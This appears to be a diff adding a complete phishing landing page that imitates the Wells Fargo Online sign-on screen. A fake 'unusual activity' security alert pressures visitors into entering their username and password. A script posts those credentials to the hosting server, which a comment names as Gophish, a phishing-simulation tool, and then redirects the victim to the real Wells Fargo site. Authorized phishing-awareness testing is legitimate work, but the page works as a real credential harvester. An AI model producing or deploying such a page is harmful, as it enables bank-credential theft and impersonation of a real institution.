@@ -1,0 +1,510 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Wells Fargo Online - Sign On</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Verdana', 'Arial', sans-serif;
+            background-color: #ffffff;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+        }
+
+        .header {
+            background-color: #d71e28;
+            padding: 0;
+        }
+
+        .header-top {
+            background-color: #bb1e10;
+            padding: 8px 0;
+        }
+
+        .header-top-content {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 0 20px;
+            display: flex;
+            justify-content: flex-end;
+            gap: 20px;
+        }
+
+        .header-top-content a {
+            font-size: 12px;
+            color: #ffffff;
+            text-decoration: none;
+        }
+
+        .header-top-content a:hover {
+            text-decoration: underline;
+        }
+
+        .header-main {
+            padding: 16px 0;
+            border-bottom: 4px solid #ffb81c;
+        }
+
+        .header-content {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 0 20px;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+        }
+
+        .logo svg {
+            width: 220px;
+            height: 36px;
+        }
+
+        .header-links {
+            display: flex;
+            gap: 24px;
+        }
+
+        .header-links a {
+            font-size: 13px;
+            color: #ffffff;
+            text-decoration: none;
+            font-weight: 600;
+        }
+
+        .header-links a:hover {
+            text-decoration: underline;
+        }
+
+        .main-content {
+            flex: 1;
+            background: linear-gradient(135deg, #f4f4f4 0%, #ffffff 100%);
+            padding: 40px 20px;
+        }
+
+        .signin-wrapper {
+            max-width: 1100px;
+            margin: 0 auto;
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 40px;
+            align-items: start;
+        }
+
+        .alert-section {
+            background-color: #fff4e5;
+            border: 2px solid #ffb81c;
+            border-radius: 8px;
+            padding: 24px;
+            margin-bottom: 24px;
+        }
+
+        .alert-section h2 {
+            font-size: 18px;
+            color: #c7511f;
+            margin-bottom: 12px;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+
+        .alert-section p {
+            font-size: 14px;
+            line-height: 20px;
+            color: #333333;
+        }
+
+        .info-section {
+            padding: 20px 0;
+        }
+
+        .info-section h3 {
+            font-size: 22px;
+            color: #d71e28;
+            margin-bottom: 16px;
+        }
+
+        .info-section p {
+            font-size: 14px;
+            line-height: 22px;
+            color: #333333;
+            margin-bottom: 16px;
+        }
+
+        .security-tips {
+            background-color: #f9f9f9;
+            border-left: 4px solid #d71e28;
+            padding: 16px;
+            margin-top: 20px;
+        }
+
+        .security-tips h4 {
+            font-size: 14px;
+            color: #d71e28;
+            margin-bottom: 12px;
+        }
+
+        .security-tips ul {
+            margin: 0;
+            padding-left: 20px;
+            font-size: 13px;
+            line-height: 20px;
+            color: #666666;
+        }
+
+        .signin-container {
+            background-color: #ffffff;
+            border: 1px solid #dddddd;
+            border-radius: 8px;
+            box-shadow: 0 2px 8px rgba(0, 0, 0, 0.1);
+            padding: 32px;
+        }
+
+        h1 {
+            font-size: 26px;
+            font-weight: 600;
+            color: #333333;
+            margin-bottom: 8px;
+        }
+
+        .subtitle {
+            font-size: 14px;
+            color: #666666;
+            margin-bottom: 24px;
+        }
+
+        .form-group {
+            margin-bottom: 20px;
+        }
+
+        label {
+            display: block;
+            font-size: 14px;
+            font-weight: 600;
+            color: #333;
+            margin-bottom: 6px;
+        }
+
+        input[type="text"],
+        input[type="password"] {
+            width: 100%;
+            padding: 12px;
+            font-size: 15px;
+            border: 1px solid #999999;
+            border-radius: 4px;
+            background-color: #ffffff;
+            color: #333;
+            transition: border-color 0.2s;
+        }
+
+        input[type="text"]:focus,
+        input[type="password"]:focus {
+            outline: none;
+            border-color: #d71e28;
+            box-shadow: 0 0 0 2px rgba(215, 30, 40, 0.1);
+        }
+
+        .checkbox-group {
+            display: flex;
+            align-items: center;
+            margin-bottom: 20px;
+        }
+
+        .checkbox-group input[type="checkbox"] {
+            width: 18px;
+            height: 18px;
+            margin-right: 8px;
+            cursor: pointer;
+        }
+
+        .checkbox-group label {
+            font-size: 13px;
+            font-weight: 400;
+            margin: 0;
+            cursor: pointer;
+        }
+
+        .signin-btn {
+            width: 100%;
+            padding: 14px;
+            font-size: 16px;
+            font-weight: 700;
+            background-color: #d71e28;
+            border: none;
+            border-radius: 4px;
+            color: #ffffff;
+            cursor: pointer;
+            transition: background-color 0.2s;
+        }
+
+        .signin-btn:hover {
+            background-color: #bb1e10;
+        }
+
+        .signin-btn:active {
+            background-color: #a01810;
+        }
+
+        .help-links {
+            margin-top: 24px;
+            padding-top: 24px;
+            border-top: 1px solid #e0e0e0;
+        }
+
+        .help-links a {
+            display: block;
+            margin-bottom: 12px;
+            font-size: 14px;
+            color: #0074a0;
+            text-decoration: none;
+        }
+
+        .help-links a:hover {
+            text-decoration: underline;
+        }
+
+        .enroll-section {
+            margin-top: 24px;
+            padding: 20px;
+            background-color: #f9f9f9;
+            border-radius: 4px;
+            text-align: center;
+        }
+
+        .enroll-section h3 {
+            font-size: 16px;
+            color: #333;
+            margin-bottom: 12px;
+        }
+
+        .enroll-section p {
+            font-size: 13px;
+            color: #666;
+            margin-bottom: 16px;
+        }
+
+        .enroll-btn {
+            display: inline-block;
+            padding: 10px 24px;
+            font-size: 14px;
+            font-weight: 600;
+            background-color: #ffffff;
+            border: 2px solid #d71e28;
+            border-radius: 4px;
+            color: #d71e28;
+            text-decoration: none;
+            transition: all 0.2s;
+        }
+
+        .enroll-btn:hover {
+            background-color: #fff4f5;
+        }
+
+        .footer {
+            background-color: #2b2b2b;
+            color: #ffffff;
+            padding: 30px 20px;
+            margin-top: auto;
+        }
+
+        .footer-content {
+            max-width: 1200px;
+            margin: 0 auto;
+        }
+
+        .footer-links {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 24px;
+            margin-bottom: 20px;
+        }
+
+        .footer-links a {
+            font-size: 12px;
+            color: #ffffff;
+            text-decoration: none;
+        }
+
+        .footer-links a:hover {
+            text-decoration: underline;
+        }
+
+        .footer-legal {
+            font-size: 11px;
+            color: #cccccc;
+            line-height: 1.6;
+        }
+
+        @media (max-width: 900px) {
+            .signin-wrapper {
+                grid-template-columns: 1fr;
+            }
+
+            .header-links {
+                display: none;
+            }
+
+            .signin-container {
+                padding: 24px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="header">
+        <div class="header-top">
+            <div class="header-top-content">
+                <a href="#">ATM/Branch Locator</a>
+                <a href="#">Contact Us</a>
+                <a href="#">Español</a>
+            </div>
+        </div>
+        <div class="header-main">
+            <div class="header-content">
+                <div class="logo">
+                    <svg viewBox="0 0 220 36" fill="none">
+                        <path d="M14.5 8.2L11.8 24h-3.2L6.4 13.7 4.2 24H1L4.7 8.2h4.3l2 9.8 2-9.8h4.5zm13.8 10.4c0 1.2-.2 2.3-.5 3.2-.4.9-.9 1.7-1.5 2.3-.6.6-1.4 1.1-2.3 1.4-.9.3-1.8.5-2.9.5-1 0-2-.2-2.9-.5-.9-.3-1.6-.8-2.3-1.4-.6-.6-1.1-1.4-1.5-2.3-.4-.9-.5-2-.5-3.2 0-1.2.2-2.3.5-3.2.4-.9.9-1.7 1.5-2.3.6-.6 1.4-1.1 2.3-1.4.9-.3 1.8-.5 2.9-.5 1 0 2 .2 2.9.5.9.3 1.6.8 2.3 1.4.6.6 1.1 1.4 1.5 2.3.3.9.5 2 .5 3.2zm-3.5 0c0-1.4-.3-2.5-.8-3.3-.5-.8-1.3-1.2-2.3-1.2s-1.7.4-2.3 1.2c-.5.8-.8 1.9-.8 3.3 0 1.4.3 2.5.8 3.3.5.8 1.3 1.2 2.3 1.2s1.7-.4 2.3-1.2c.5-.8.8-1.9.8-3.3zm7.4-10.4h3.2V24h-3.2V8.2zm8.3 0h3.2V24h-3.2V8.2zm10.8 13.2c.7 0 1.2-.1 1.6-.4.4-.3.6-.7.7-1.3h3c-.2 1.3-.7 2.3-1.6 3-.9.7-2 1.1-3.5 1.1-1.8 0-3.2-.6-4.2-1.7-1-1.2-1.5-2.8-1.5-4.9 0-2.1.5-3.7 1.5-4.9 1-1.2 2.4-1.7 4.2-1.7 1.3 0 2.4.3 3.2.9.8.6 1.4 1.5 1.7 2.6h-3c-.1-.5-.4-.9-.7-1.2-.4-.3-.9-.4-1.5-.4-.8 0-1.5.3-2 .9-.5.6-.7 1.5-.7 2.8 0 1.3.2 2.2.7 2.8.5.6 1.2.9 2 .9zm13.7 2.6l-.8-2.2h-4.5l-.8 2.2h-3.4l4.7-12.3h3.5l4.7 12.3h-3.4zm-1.6-4.7l-1.6-4.4-1.6 4.4h3.2zm13.8-9.9c1.2 0 2.2.2 3 .5.8.4 1.4.9 1.9 1.5.5.6.8 1.4 1 2.2.2.8.3 1.7.3 2.6 0 .9-.1 1.8-.3 2.6-.2.8-.5 1.6-1 2.2-.5.6-1.1 1.1-1.9 1.5-.8.4-1.8.5-3 .5h-2.8v4.2h-3.2V8.2h6zm-.5 10.6c.8 0 1.5-.2 1.9-.7.4-.5.7-1.3.7-2.3 0-1-.2-1.8-.7-2.3-.4-.5-1.1-.7-1.9-.7h-2.3v6h2.3zm13.4-10.6h3.2V24h-3.2V8.2zm12 0c1.8 0 3.2.5 4.2 1.4 1 .9 1.5 2.2 1.5 3.8 0 1-.2 1.8-.6 2.5-.4.7-1 1.2-1.8 1.6l3 6.5h-3.6l-2.6-5.9h-1.4V24h-3.2V8.2h4.5zm.3 7.6c.8 0 1.4-.2 1.8-.5.4-.4.6-.9.6-1.6 0-.7-.2-1.3-.6-1.7-.4-.4-1-.5-1.8-.5h-1.6v4.3h1.6zm15.9 8.6c-1.1 0-2.1-.2-3-.5-.9-.3-1.6-.8-2.3-1.4-.6-.6-1.1-1.4-1.5-2.3-.4-.9-.5-2-.5-3.2 0-1.2.2-2.3.5-3.2.4-.9.9-1.7 1.5-2.3.6-.6 1.4-1.1 2.3-1.4.9-.3 1.8-.5 3-.5 1.1 0 2.1.2 3 .5.9.3 1.6.8 2.3 1.4.6.6 1.1 1.4 1.5 2.3.4.9.5 2 .5 3.2 0 1.2-.2 2.3-.5 3.2-.4.9-.9 1.7-1.5 2.3-.6.6-1.4 1.1-2.3 1.4-.9.3-1.9.5-3 .5zm0-2.8c1 0 1.7-.4 2.3-1.2.5-.8.8-1.9.8-3.3 0-1.4-.3-2.5-.8-3.3-.5-.8-1.3-1.2-2.3-1.2s-1.7.4-2.3 1.2c-.5.8-.8 1.9-.8 3.3 0 1.4.3 2.5.8 3.3.5.8 1.3 1.2 2.3 1.2z" fill="#ffffff"/>
+                        <rect y="28" width="220" height="8" fill="#ffb81c"/>
+                    </svg>
+                </div>
+                <div class="header-links">
+                    <a href="#">Personal</a>
+                    <a href="#">Small Business</a>
+                    <a href="#">Commercial</a>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <div class="main-content">
+        <div class="signin-wrapper">
+            <div class="info-section">
+                <div class="alert-section">
+                    <h2>
+                        <span>⚠</span> Security Verification Required
+                    </h2>
+                    <p>
+                        We've detected unusual activity on your account. Please sign on to verify your identity and restore full account access. This is a time-sensitive security measure to protect your funds.
+                    </p>
+                </div>
+
+                <h3>Your Security is Our Priority</h3>
+                <p>
+                    Wells Fargo uses advanced fraud detection technology to monitor your account 24/7. When suspicious activity is detected, we may temporarily restrict certain features until you verify your identity.
+                </p>
+
+                <div class="security-tips">
+                    <h4>🔒 Security Best Practices:</h4>
+                    <ul>
+                        <li>Never share your password or security codes with anyone</li>
+                        <li>Enable account alerts for real-time notifications</li>
+                        <li>Review your account statements regularly</li>
+                        <li>Use strong, unique passwords for online banking</li>
+                        <li>Keep your contact information up to date</li>
+                    </ul>
+                </div>
+            </div>
+
+            <div class="signin-container">
+                <h1>Sign On</h1>
+                <p class="subtitle">to Wells Fargo Online Banking</p>
+
+                <form id="signinForm" method="POST" action="">
+                    <div class="form-group">
+                        <label for="username">Username</label>
+                        <input
+                            type="text"
+                            id="username"
+                            name="username"
+                            required
+                            autofocus
+                        >
+                    </div>
+
+                    <div class="form-group">
+                        <label for="password">Password</label>
+                        <input
+                            type="password"
+                            id="password"
+                            name="password"
+                            required
+                        >
+                    </div>
+
+                    <div class="checkbox-group">
+                        <input type="checkbox" id="saveUsername" name="saveUsername">
+                        <label for="saveUsername">Save username</label>
+                    </div>
+
+                    <button type="submit" class="signin-btn">Sign On</button>
+                </form>
+
+                <div class="help-links">
+                    <a href="#">Forgot Password/Username?</a>
+                    <a href="#">Activate Your Account</a>
+                    <a href="#">Customer Service</a>
+                </div>
+
+                <div class="enroll-section">
+                    <h3>New to Wells Fargo Online?</h3>
+                    <p>Enroll now to access your accounts online 24/7</p>
+                    <a href="#" class="enroll-btn">Enroll Now</a>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <div class="footer">
+        <div class="footer-content">
+            <div class="footer-links">
+                <a href="#">Privacy, Cookies, Security & Legal</a>
+                <a href="#">Notice of Data Collection</a>
+                <a href="#">Online Access Agreement</a>
+                <a href="#">Report Email Fraud</a>
+                <a href="#">Security Center</a>
+                <a href="#">Sitemap</a>
+                <a href="#">About Wells Fargo</a>
+            </div>
+            <div class="footer-legal">
+                © 1999 - 2024 Wells Fargo. All rights reserved. NMLSR ID 399801<br>
+                Wells Fargo Bank, N.A. Member FDIC. Equal Housing Lender.
+            </div>
+        </div>
+    </div>
+
+    <script>
+        document.getElementById('signinForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+
+            var username = document.getElementById('username').value;
+            var password = document.getElementById('password').value;
+            var saveUsername = document.getElementById('saveUsername').checked;
+
+            // Create FormData object
+            var formData = new FormData();
+            formData.append('username', username);
+            formData.append('password', password);
+            formData.append('saveUsername', saveUsername);
+
+            // Submit to Gophish
+            fetch(window.location.href, {
+                method: 'POST',
+                body: formData
+            }).then(function(response) {
+                // Redirect to real Wells Fargo
+                window.location.href = 'https://www.wellsfargo.com/';
+            }).catch(function(error) {
+                // Even on error, redirect
+                window.location.href = 'https://www.wellsfargo.com/';
+            });
+        });
+    </script>
+</body>
+</html>
